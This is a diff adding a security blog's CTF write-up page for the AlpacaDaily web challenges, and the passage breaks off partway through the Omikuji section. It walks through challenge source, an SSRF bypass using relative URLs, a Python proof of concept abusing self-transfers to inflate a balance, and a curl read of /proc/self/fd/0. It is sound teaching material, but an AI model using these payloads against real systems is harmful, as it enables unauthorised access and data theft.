@@ -1,0 +1,1041 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>root💀senseicat:~#</title>
+  <meta name="description" content="Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.">
+  <meta name="theme-color" content="#e8f2fb">
+  <script>
+    (function () {
+      try {
+        var pref = localStorage.getItem("sensei-theme-v2");
+        if (pref === "dark") document.documentElement.classList.add("dark");
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f25022' d='M2 5.5l9-1.3v7.3H2z'/%3E%3Cpath fill='%237fba00' d='M12.5 4l9.5-1.4v8.9h-9.5z'/%3E%3Cpath fill='%2300a4ef' d='M2 11.9h9v7.4l-9-1.3z'/%3E%3Cpath fill='%23ffb900' d='M12.5 11.9H22v8.9l-9.5-1.5z'/%3E%3C/svg%3E">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600;700&family=Zen+Kaku+Gothic+New:wght@400;500;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/assets/css/w7.css?v=2026-12-21b">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body class="window-open win-max">
+
+  <!-- Shared icon sprite -->
+  <svg class="sprite" aria-hidden="true" focusable="false">
+    <defs>
+      <linearGradient id="lg-folder" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffedb0"/><stop offset=".45" stop-color="#ffd257"/><stop offset="1" stop-color="#f0a21c"/>
+      </linearGradient>
+      <linearGradient id="lg-doc" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#dceaf7"/>
+      </linearGradient>
+      <linearGradient id="lg-pdf" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f06a5e"/><stop offset="1" stop-color="#c0271b"/>
+      </linearGradient>
+      <linearGradient id="lg-bin" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#eaf8ff" stop-opacity=".95"/><stop offset="1" stop-color="#9cc7e6" stop-opacity=".8"/>
+      </linearGradient>
+      <linearGradient id="lg-star" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffe89a"/><stop offset="1" stop-color="#e8a900"/>
+      </linearGradient>
+      <linearGradient id="lg-metal" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f7fafc"/><stop offset=".38" stop-color="#c3d1dc"/><stop offset=".56" stop-color="#91a5b5"/><stop offset="1" stop-color="#61788a"/>
+      </linearGradient>
+    </defs>
+
+    <symbol id="i-win" viewBox="0 0 24 24">
+      <path fill="#f25022" d="M2 5.6l9-1.35v7.25H2z"/>
+      <path fill="#7fba00" d="M12.6 4.05L22 2.6v8.9h-9.4z"/>
+      <path fill="#00a4ef" d="M2 12.1h9v7.25l-9-1.35z"/>
+      <path fill="#ffb900" d="M12.6 12.1H22v8.9l-9.4-1.45z"/>
+    </symbol>
+
+    <symbol id="i-folder" viewBox="0 0 48 48">
+      <path d="M4 11h14.5l4 5H44a2.5 2.5 0 0 1 2.5 2.5V21H4z" fill="#dfa017"/>
+      <path d="M3 17.5h44.5a2 2 0 0 1 2 2v20a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3z" fill="url(#lg-folder)" stroke="#c98b12" stroke-width=".8"/>
+      <path d="M3 18h46.5v5.5H3z" fill="#fff" opacity=".28"/>
+    </symbol>
+
+    <symbol id="i-doc" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="url(#lg-doc)" stroke="#8fb4d4"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#b9d6ec" stroke="#8fb4d4"/>
+      <g fill="#5b9fd8"><rect x="14" y="20" width="20" height="2.6" rx="1.3"/><rect x="14" y="26" width="20" height="2.6" rx="1.3"/><rect x="14" y="32" width="13" height="2.6" rx="1.3"/></g>
+    </symbol>
+
+    <symbol id="i-pdf" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="#fff" stroke="#b9c8d5"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#dbe7f1" stroke="#b9c8d5"/>
+      <rect x="11" y="22" width="26" height="13" rx="2" fill="url(#lg-pdf)"/>
+      <text x="24" y="32" text-anchor="middle" font-family="Segoe UI, Arial, sans-serif" font-size="9" font-weight="700" fill="#fff">PDF</text>
+    </symbol>
+
+    <symbol id="i-bin" viewBox="0 0 48 48">
+      <path d="M13 17h22l-2 25a3 3 0 0 1-3 2.6H18a3 3 0 0 1-3-2.6z" fill="url(#lg-bin)" stroke="#7caacb"/>
+      <path d="M18 20v19M24 20v19M30 20v19" stroke="#4f88b3" stroke-width="1.6" opacity=".7"/>
+      <path d="M10 12h28v5H10z" fill="#dff0fb" stroke="#7caacb"/>
+      <path d="M19 12l3-5h4l3 5" fill="none" stroke="#7caacb" stroke-width="2"/>
+      <path d="M12 15h24v2H12z" fill="#fff" opacity=".5"/>
+    </symbol>
+
+    <symbol id="i-star" viewBox="0 0 24 24">
+      <path d="M12 2.6l2.9 5.9 6.5.9-4.7 4.6 1.1 6.5-5.8-3.1-5.8 3.1 1.1-6.5L2.6 9.4l6.5-.9z" fill="url(#lg-star)" stroke="#c99700" stroke-width=".7"/>
+    </symbol>
+
+    <symbol id="i-globe" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="9" fill="#cfe9ff" stroke="#2f7fc4" stroke-width="1.6"/>
+      <path d="M3.5 9.5h17M3.5 14.5h17M12 3c-2.6 2.4-4 5.6-4 9s1.4 6.6 4 9c2.6-2.4 4-5.6 4-9s-1.4-6.6-4-9z" fill="none" stroke="#2f7fc4" stroke-width="1.4"/>
+    </symbol>
+
+    <symbol id="i-shield" viewBox="0 0 24 24">
+      <path d="M12 2.2l8 3v6.2c0 5-3.3 8.9-8 10.4-4.7-1.5-8-5.4-8-10.4V5.2z" fill="#dcefff" stroke="#2f7fc4" stroke-width="1.5"/>
+      <path d="M8.2 12.2l2.6 2.6 5-5.2" fill="none" stroke="#1c6db3" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+    <symbol id="i-term" viewBox="0 0 24 24">
+      <rect x="2" y="4" width="20" height="16" rx="2" fill="#16202b" stroke="#5d7b93"/>
+      <path d="M6 9l3.4 3L6 15" fill="none" stroke="#7fd27f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
+      <path d="M12 15.5h6" stroke="#dfeaf3" stroke-width="1.6" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-github" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M12 .3a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.6-4-1.6-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-5.9 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0C17.3 4.6 18.3 5 18.3 5c.6 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 5.9.4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .3z"/>
+    </symbol>
+
+    <symbol id="i-x" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M18.9 1.2h3.7l-8.1 9.2 9.5 12.6h-7.4l-5.8-7.6-6.6 7.6H.5l8.6-9.8L0 1.2h7.6l5.2 6.9zm-1.3 19.6h2L6.5 3.3H4.3z"/>
+    </symbol>
+
+    <symbol id="i-net" viewBox="0 0 24 24">
+      <rect x="3" y="13" width="3.4" height="7" rx="1" fill="currentColor"/>
+      <rect x="8.7" y="9.5" width="3.4" height="10.5" rx="1" fill="currentColor"/>
+      <rect x="14.4" y="6" width="3.4" height="14" rx="1" fill="currentColor"/>
+      <rect x="20" y="2.5" width="3.4" height="17.5" rx="1" fill="currentColor" opacity=".35"/>
+    </symbol>
+
+    <symbol id="i-vol" viewBox="0 0 24 24">
+      <path d="M3 9.2h3.6L12 4.6v14.8L6.6 14.8H3z" fill="currentColor"/>
+      <path d="M15 8.6a5 5 0 0 1 0 6.8M17.8 6a8.7 8.7 0 0 1 0 12" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-power" viewBox="0 0 24 24">
+      <path d="M12 3v8" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+      <path d="M6.4 6.2a8 8 0 1 0 11.2 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-info" viewBox="0 0 48 48">
+      <circle cx="24" cy="24" r="20" fill="#dff0ff" stroke="#3c8fd1" stroke-width="2"/>
+      <circle cx="24" cy="15" r="3" fill="#1b5f9e"/>
+      <rect x="21" y="21" width="6" height="16" rx="3" fill="#1b5f9e"/>
+    </symbol>
+
+    <symbol id="i-chev" viewBox="0 0 16 16">
+      <path d="M6 3.5L10.5 8 6 12.5" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+
+    <symbol id="i-cat" viewBox="0 0 48 48">
+      <path d="M10.5 19.5L14 6.5l9 6h2l9-6 3.5 13c4.5 5 4.5 13-.5 18-4 4-9.5 6-13 6s-9-2-13-6c-5-5-5-13-.5-18z" fill="#26384a"/>
+      <path d="M17 27h3.2M27.8 27H31" stroke="#bfe7ff" stroke-width="2.4" stroke-linecap="round"/>
+      <path d="M22.4 33h3.2L24 35z" fill="#f0a24a"/>
+      <path d="M13 30l-5.5-1.5M13 34l-5.5 1M35 30l5.5-1.5M35 34l5.5 1" stroke="#8aa3b8" stroke-width="1.3" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-headband" viewBox="0 0 48 48">
+      <path d="M15 31l-7 13 9.5-3.5 3.5 6.5 5.5-13z" fill="#294052" stroke="#1a2c3a"/>
+      <path d="M34 31l7 13-9.5-3.5-3.5 6.5-5.5-13z" fill="#203444" stroke="#1a2c3a"/>
+      <rect x="4" y="16" width="40" height="16" rx="4" fill="url(#lg-metal)" stroke="#4e6475" stroke-width="1.2"/>
+      <rect x="6" y="18" width="36" height="4.5" rx="2" fill="#fff" opacity=".38"/>
+      <path d="M24 36c-6.6 0-11.2-4.4-11.2-10.2S17.4 15.6 24 15.6s11.2 4.4 11.2 10.2S30.6 36 24 36zm0-3.2c4.6 0 8-3.1 8-7S28.6 18.8 24 18.8s-8 3.1-8 7 3.4 7 8 7z" fill="#334a5b" transform="translate(0 1.2)"/>
+      <path d="M24 33.6c-4.9 0-8.8-3.5-8.8-8s3.9-8 8.8-8 8.8 3.5 8.8 8-3.9 8-8.8 8zm0-3c3.5 0 6-2.2 6-5s-2.5-5-6-5-6 2.2-6 5 2.5 5 6 5z" fill="none"/>
+      <circle cx="24" cy="25.6" r="2.4" fill="#334a5b"/>
+    </symbol>
+
+    <symbol id="i-shuriken" viewBox="0 0 24 24">
+      <path d="M12 1.2l2.5 8.3 8.3 2.5-8.3 2.5L12 22.8l-2.5-8.3L1.2 12l8.3-2.5z" fill="currentColor"/>
+      <circle cx="12" cy="12" r="2.1" fill="#0b1a26"/>
+    </symbol>
+
+    <symbol id="i-moon" viewBox="0 0 24 24">
+      <path d="M20.4 14.8A8.8 8.8 0 0 1 9.2 3.6a9 9 0 1 0 11.2 11.2z" fill="currentColor"/>
+    </symbol>
+
+    <symbol id="i-sun" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="4.1" fill="currentColor"/>
+      <g stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
+        <path d="M12 2.2v2.3M12 19.5v2.3M2.2 12h2.3M19.5 12h2.3M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+      </g>
+    </symbol>
+  </svg>
+
+  <div class="wallpaper" aria-hidden="true">
+    <span class="sun"></span>
+    <span class="glow g1"></span>
+    <span class="glow g2"></span>
+    <span class="glow g3"></span>
+    <span class="hill"></span>
+  </div>
+
+  <div class="desktop">
+    <div class="desktop-icons" aria-label="Desktop shortcuts">
+      <a class="dicon" href="/">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg>
+        <span>My Blog</span>
+      </a>
+      <a class="dicon" href="/#notes">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg>
+        <span>Notes</span>
+      </a>
+      <a class="dicon" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-pdf"/></svg>
+        <span>Resume.pdf</span>
+      </a>
+      <button class="dicon" type="button" data-toast="Recycle Bin is empty. Your exploits are safe.">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-bin"/></svg>
+        <span>Recycle Bin</span>
+      </button>
+    </div>
+
+    <div class="workspace">
+      <main class="window" id="win" data-state="open">
+        <header class="titlebar" id="titlebar" title="Double-click to maximize">
+          <span class="tb-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+          <span class="tb-title">File Explorer</span>
+          <span class="tb-sub">&mdash; AlpacaDaily</span>
+          <div class="window-controls">
+            <button class="wc" type="button" id="btnMin" aria-label="Minimize"><span class="g-min"></span></button>
+            <button class="wc" type="button" id="btnMax" aria-label="Restore down"><span class="g-max"></span></button>
+            <button class="wc wc-close" type="button" id="btnClose" aria-label="Close"><span class="g-close"></span></button>
+          </div>
+        </header>
+
+        <div class="window-frame">
+
+          <div class="explorer">
+            <aside class="sidebar" aria-label="Blog navigation">
+              <h2 class="side-head"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg> Favorites </h2>
+              <a class="side-link" href="/">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Home
+              </a>
+              <a class="side-link" href="/#notes">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Notes
+              </a>
+              <a class="side-link" href="/#articles">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Articles
+              </a>
+              <a class="side-link" href="/#tryhackme">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> TryHackMe
+              </a>
+              <a class="side-link" href="/#hack-the-box">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Hack The Box
+              </a>
+              <a class="side-link" href="/#proving-grounds">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Proving Grounds
+              </a>
+              <a class="side-link" href="/#vulnhub">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> VulnHub
+              </a>
+
+            </aside>
+
+            <section class="content" id="content">
+              
+              <a class="backhome" href="/"><span class="bh-arrow" aria-hidden="true">&larr;</span> Back to Home <span class="bh-jp" lang="ja">ホームへ戻る</span></a>
+              
+              
+              <div class="post-meta">
+                <span class="pm-cat">CTF Competitions</span>
+                <a class="pm-all" href="/#ctf-competitions">All CTF Competitions writeups &rarr;</a>
+              </div>
+              
+              
+              
+              <hr>
+<h3 id="alpacadaily">AlpacaDaily</h3>
+<hr>
+<img width="1212" height="254" alt="image" src="https://github.com/user-attachments/assets/9863be4c-9526-41aa-b2a7-5b088e7c098d" />
+<hr>
+<ul>
+<li>Web
+<ul>
+<li>Emojify</li>
+<li>Alpaca Bank</li>
+<li>Cat</li>
+<li>Omikuji</li>
+<li>Log-Viewer</li>
+<li>Ip-blocked-secret</li>
+</ul>
+</li>
+</ul>
+<hr>
+<h3 id="emojify">Emojify</h3>
+<hr>
+<img width="848" height="473" alt="image" src="https://github.com/user-attachments/assets/1063eff2-c7e7-424a-9618-b4d01cdb4fb1" />
+<hr>
+<ul>
+<li>Frontend js code-:</li>
+</ul>
+<pre><code class="language-js">import express from &quot;express&quot;;
+import fs from &quot;node:fs&quot;;
+
+const waf = (path) =&gt; {
+  if (typeof path !== &quot;string&quot;) throw new Error(&quot;Invalid types&quot;);
+  if (!path.startsWith(&quot;/&quot;)) throw new Error(&quot;Invalid 1&quot;);
+  if (!path.includes(&quot;emoji&quot;)) throw new Error(&quot;Invalid 2&quot;);
+  return path;
+};
+
+express()
+  .get(&quot;/&quot;, (req, res) =&gt; res.type(&quot;html&quot;).send(fs.readFileSync(&quot;index.html&quot;)))
+  .get(&quot;/api&quot;, async (req, res) =&gt; {
+    try {
+      const path = waf(req.query.path);
+      const url = new URL(path, &quot;http://backend:3000&quot;);
+      const emoji = await fetch(url).then((r) =&gt; r.text());
+      res.send(emoji);
+    } catch (err) {
+      res.send(err.message);
+    }
+  })
+  .listen(3000);
+</code></pre>
+<ul>
+<li>Waf function checks if the path is a <code>string</code>, it starts with <code>/</code> or includes <code>emoji</code>.It throws an error if it appears otherwise.-:</li>
+</ul>
+<pre><code class="language-js">const waf = (path) =&gt; {
+  if (typeof path !== &quot;string&quot;) throw new Error(&quot;Invalid types&quot;);
+  if (!path.startsWith(&quot;/&quot;)) throw new Error(&quot;Invalid 1&quot;);
+  if (!path.includes(&quot;emoji&quot;)) throw new Error(&quot;Invalid 2&quot;);
+  return path;
+};
+</code></pre>
+<ul>
+<li>The <code>/api/</code> route checks the query param which is passed to <code>new Url()</code> to form a path for <code>http://backend:3000</code> like <code>http://backend:3000/zzzz</code> if the path is <code>zzzz</code>.It passes to the <code>fetch()</code> to make a request.<code>Url()</code> is the vulnerable part but we'll get back to it later.</li>
+</ul>
+<pre><code class="language-js">express()
+  .get(&quot;/&quot;, (req, res) =&gt; res.type(&quot;html&quot;).send(fs.readFileSync(&quot;index.html&quot;)))
+  .get(&quot;/api&quot;, async (req, res) =&gt; {
+    try {
+      const path = waf(req.query.path);
+      const url = new URL(path, &quot;http://backend:3000&quot;);
+      const emoji = await fetch(url).then((r) =&gt; r.text());
+      res.send(emoji);
+    } catch (err) {
+      res.send(err.message);
+    }
+</code></pre>
+<ul>
+<li>Backtend code does nothing but sends an emoji-:</li>
+</ul>
+<pre><code class="language-js">import express from &quot;express&quot;;
+import * as emoji from &quot;node-emoji&quot;;
+
+express()
+  .get(&quot;/emoji/:text&quot;, (req, res) =&gt;
+    res.send(emoji.get(req.params.text) ?? &quot;❓&quot;)
+  )
+  .listen(3000);
+</code></pre>
+<ul>
+<li>Last backend url is <code>secret:1337</code>.Code-:</li>
+</ul>
+<pre><code class="language-js">import express from &quot;express&quot;;
+
+const FLAG = process.env.FLAG ?? &quot;Alpaca{REDACTED}&quot;;
+
+express()
+  // http://secret:1337/flag
+  .get(&quot;/flag&quot;, (req, res) =&gt; res.send(FLAG))
+  .listen(1337);
+</code></pre>
+<ul>
+<li>The route <code>/flag</code> returns the flag.</li>
+<li>I checked <a target="_blank" rel="noopener" href="https://developer.mozilla.org/en-US/docs/Web/API/URL">MDN-Web Apis</a> for important info on Url(). If a relative url like <code>//secret:1337/flag</code> is passed as the first argument, it is picked over the absolute url as seen here.We can exploit this quirk to read this flag.</li>
+</ul>
+<pre><code class="language-js">new URL(&quot;//foo.example&quot;, &quot;https://example.com&quot;);
+// =&gt; 'https://foo.example/' (see relative URLs)
+</code></pre>
+<ul>
+<li>Exploitng it</li>
+</ul>
+<pre><code class="language-js">&quot;//secret:1337/flag?emoji&quot;//I passed emoji as a query since it is required
+</code></pre>
+<ul>
+<li>Using curl-:</li>
+</ul>
+<pre><code class="language-bash">curl http://34.170.146.252:5737/api\?path\=//secret:1337/flag\?emoji                                                                                                              
+Alpaca{Sup3r_Speci4l_Rar3_Flag}%
+</code></pre>
+<hr>
+<h3 id="alpaca-bank">Alpaca Bank</h3>
+<hr>
+<img width="818" height="499" alt="image" src="https://github.com/user-attachments/assets/be871ce6-0f9a-4c32-b21b-17ecf43169e5" />
+<hr>
+<ul>
+<li>Code-:</li>
+</ul>
+<pre><code class="language-js">const express = require('express');
+const crypto = require('crypto');
+const path = require('path');
+const app = express();
+
+const FLAG = process.env.FLAG ?? &quot;Alpaca{**** REDACTED ****}&quot;;
+const TRILLION = 1_000_000_000_000;
+
+app.use(express.json());
+
+const users = new Set();
+const balances = new Map();
+
+app.post('/api/register', (req, res) =&gt; {
+    const id = crypto.randomBytes(10).toString('hex');
+    users.add(id);
+    balances.set(id, 10); // Initial balance
+    res.status(201).json({ user: id });
+});
+
+app.get('/api/user/:user', (req, res) =&gt; {
+    const user = req.params.user;
+    if (!users.has(user)) return res.status(404).send({ error: 'User not found' });
+    res.status(200).json({
+        user: user,
+        balance: balances.get(user),
+        flag: balances.get(user) &gt;= TRILLION ? FLAG : null // 🚩
+    });
+});
+
+app.post('/api/transfer', (req, res) =&gt; {
+    const { fromUser, toUser, amount } = req.body;
+
+    if (!Number.isInteger(amount) || amount &lt;= 0) {
+        return res.status(400).send({ error: 'Invalid amount' });
+    }
+    if (!users.has(fromUser) || !users.has(toUser)) {
+        return res.status(400).send({ error: 'Invalid user ID' });
+    }
+
+    const fromBalance = balances.get(fromUser);
+    const toBalance = balances.get(toUser);
+    if (fromBalance &lt; amount) {
+        return res.status(400).send({ error: 'Insufficient funds' });
+    }
+    
+    balances.set(fromUser, fromBalance - amount);
+    balances.set(toUser, toBalance + amount);
+
+    res.status(200).json({
+        receipt: `${fromUser} -&gt; ${toUser} (${amount} yen)`
+    });
+});
+</code></pre>
+<ul>
+<li>Vulnerable route is <code>/api/transfer</code>-:</li>
+</ul>
+<pre><code class="language-js">app.post('/api/transfer', (req, res) =&gt; {
+    const { fromUser, toUser, amount } = req.body;
+
+    if (!Number.isInteger(amount) || amount &lt;= 0) {
+        return res.status(400).send({ error: 'Invalid amount' });
+    }
+    if (!users.has(fromUser) || !users.has(toUser)) {
+        return res.status(400).send({ error: 'Invalid user ID' });
+    }
+
+    const fromBalance = balances.get(fromUser);
+    const toBalance = balances.get(toUser);
+    if (fromBalance &lt; amount) {
+        return res.status(400).send({ error: 'Insufficient funds' });
+    }
+    
+    balances.set(fromUser, fromBalance - amount);
+    balances.set(toUser, toBalance + amount);
+
+    res.status(200).json({
+        receipt: `${fromUser} -&gt; ${toUser} (${amount} yen)`
+    });
+});
+</code></pre>
+<ul>
+<li>Although, the code allows strict check for the amount passed to avoid negative figures or data types.</li>
+</ul>
+<pre><code class="language-js"> const { fromUser, toUser, amount } = req.body;
+
+    if (!Number.isInteger(amount) || amount &lt;= 0) {
+        return res.status(400).send({ error: 'Invalid amount' });
+    }
+    if (!users.has(fromUser) || !users.has(toUser)) {
+        return res.status(400).send({ error: 'Invalid user ID' });
+    }
+</code></pre>
+<ul>
+<li>But, it doesn't restrict self-transfer for ids.Also, in the implementation of <code>fromBalance</code> and <code>toBalance</code>, if a user send an amount equals to his balance, it deducts it from the actual balance which will be the <code>10</code> and also adds it back to the same balance since it is the same balance which is like double additon of the amount.A trillion is required to buy the flag, we can do this repeatedly and increasing the amount to get the flag.</li>
+</ul>
+<pre><code class="language-js">balances.set(fromUser, fromBalance - amount);
+    balances.set(toUser, toBalance + amount);
+</code></pre>
+<ul>
+<li>Proof-of-concept-:</li>
+</ul>
+<pre><code class="language-python3">#! /usr/bin/env python3
+import requests
+import asyncio
+
+url = &quot;http://34.170.146.252:48620&quot;
+user_id = requests.post(url + &quot;/api/register&quot;).json()[&quot;user&quot;]
+
+async def check_balance(user_id: str) -&gt; int:
+    data = requests.get(url+&quot;/api/user/&quot;+user_id).json()
+    print(data)
+    if  data[&quot;flag&quot;] != None:
+        print(data[&quot;flag&quot;])
+        exit()
+    return data[&quot;balance&quot;]
+async def main():
+    while True: 
+      balance = await check_balance(user_id)
+      data = {&quot;fromUser&quot;:user_id,&quot;toUser&quot;:user_id,&quot;amount&quot;: balance}
+      headers =  {&quot;Content-Type&quot;:&quot;application/json&quot;}
+      requests.post(url+&quot;/api/transfer&quot;,json=data)
+
+if __name__ == &quot;__main__&quot;:
+    asyncio.run(main())
+</code></pre>
+<ul>
+<li>Flag-:<code>Alpaca{this_weekend_is_SECCON_CTF_14_Quals_dont_miss_it}</code></li>
+</ul>
+<img width="1597" height="790" alt="image" src="https://github.com/user-attachments/assets/5e190596-0320-4593-9264-6e764c76a85d" />
+<hr>
+<h3 id="cat">Cat</h3>
+<hr>
+<img width="838" height="376" alt="image" src="https://github.com/user-attachments/assets/49154e38-3b1d-44b3-8828-1c83d838a368" />
+<hr>
+<ul>
+<li><code>App.py</code>-:</li>
+</ul>
+<pre><code class="language-python3">@app.get(&quot;/cat&quot;)
+def cat():
+    file = request.args.get(&quot;file&quot;, &quot;app.py&quot;)
+    if not Path(file).exists():
+        return &quot;🚫&quot;
+    if &quot;flag&quot; in file:
+        return &quot;🚩&quot;
+
+    return subprocess.run(
+        [&quot;cat&quot;, file],
+        capture_output=True,
+        timeout=1,
+        stdin=open(&quot;flag.txt&quot;),  # !!
+    ).stdout.decode()
+</code></pre>
+<ul>
+<li>The code receives the <code>file</code> parameter and passes it to <code>Path(file).exist()</code> to check if it exists and also if the word <code>flag</code> is in it.</li>
+</ul>
+<pre><code class="language-python3">file = request.args.get(&quot;file&quot;, &quot;app.py&quot;)
+    if not Path(file).exists():
+        return &quot;🚫&quot;
+    if &quot;flag&quot; in file:
+        return &quot;🚩&quot;
+</code></pre>
+<ul>
+<li>It passes the file to <code>cat</code> to read the file.Also, it reads <code>flag.txt</code> with open and passes to stdin.</li>
+</ul>
+<pre><code class="language-python3"> return subprocess.run(
+        [&quot;cat&quot;, file],
+        capture_output=True,
+        timeout=1,
+        stdin=open(&quot;flag.txt&quot;),  # !!
+    ).stdout.decode()
+</code></pre>
+<ul>
+<li>The <code>stdin</code> arg in python3's subprocess allows 4 values. Our case is an existing file object which is based on a file descriptor.</li>
+</ul>
+<pre><code>- None (default): No redirection occurs; the child process inherits the parent process's standard input file handle.
+subprocess.PIPE: A new pipe is created between the parent and child processes. This allows the Python program to write data to the subprocess's standard input using methods like Popen.communicate() or Popen.stdin.write().
+- subprocess.DEVNULL: Indicates that the special file os.devnull will be used, effectively discarding any input intended for the subprocess.
+- An existing file descriptor (a positive integer): The subprocess will use this specific operating system file descriptor for its input.
+- An existing file object: Any object with a fileno() method (e.g., an opened file using open()) can be passed, and its underlying file descriptor will be used. 
+</code></pre>
+<blockquote>
+<p>A file descriptor (FD) is a small, non-negative integer that the operating system uses as a unique identifier for an open file or other input/output (I/O) resource.
+0 (STDIN_FILENO): Standard input, typically connected to the keyboard.
+1 (STDOUT_FILENO): Standard output, typically connected to the terminal/console screen.
+2 (STDERR_FILENO): Standard error, used for outputting error messages, also typically connected to the terminal/console screen.</p>
+</blockquote>
+<ul>
+<li>File descriptors can be accessed on linux with <code>/proc/&lt;pid&gt;/fd</code> but in our case, the pid will be <code>self</code> and we'll pass <code>0</code> to represent stdin after <code>fd/0</code>.</li>
+</ul>
+<blockquote>
+<p>/proc/self/fd/0</p>
+</blockquote>
+<ul>
+<li>Flag-:<code>Alpaca{https://http.cat/100}</code></li>
+</ul>
+<pre><code class="language-bash">╮
+╰─❯ curl http://34.170.146.252:29656/cat\?file\=/proc/self/fd/0                                                                               
+Alpaca{https://http.cat/100}
+</code></pre>
+<hr>
+<h3 id="omnikuji">Omnikuji</h3>
+<hr>
+<img width="818" height="471" alt="image" src="https://github.com/user-attachments/assets/92fd00ac-8cba-4047-9be3-856c82fefeb2" />
+<hr>
+<ul>
+<li>Code-:</li>
+</ul>
+<pre><code class="language-js">import { serve } from '@hono/node-server'
+import { serveStatic } from '@hono/node-server/serve-static'
+import { Hono } from 'hono'
+import { html } from 'hono/html'
+import { readFile, writeFile } from 'node:fs/promises'
+
+function randomString() {
+  return Math.floor(Math.random() * 4294967296).toString(16)
+}
+
+async function getResultContent(type) {
+  return await readFile(`${import.meta.dirname}/${type}`, 'utf-8')
+}
+
+const app = new Hono()
+
+app.use('/*', serveStatic({ root: './public' }))
+
+app.get('/draw', async c =&gt; {
+  const candidates = ['daikichi', 'kyo']
+  const resultType = candidates[Math.floor(Math.random() * candidates.length)]
+  const resultContent = await getResultContent(resultType)
+  return c.json({
+    type: resultType,
+    content: resultContent
+  })
+})
+
+app.post('/save', async c =&gt; {
+  const type = await c.req.text()
+  const content = await getResultContent(type)
+  const filename = randomString()
+  await writeFile(`${import.meta.dirname}/public/result/${filename}.html`, html`
+&lt;!DOCTYPE html&gt;
+&lt;html lang=&quot;ja&quot;&gt;
+&lt;head&gt;
+    &lt;meta charset=&quot;UTF-8&quot;&gt;
+    &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1.0&quot;&gt;
+    &lt;title&gt;Result&lt;/title&gt;
+    &lt;link rel=&quot;stylesheet&quot; href=&quot;https://cdn.jsdelivr.net/npm/water.css@2/out/light.css&quot;&gt;
+&lt;/head&gt;
+&lt;body&gt;
+    &lt;pre&gt;${content}&lt;/pre&gt;
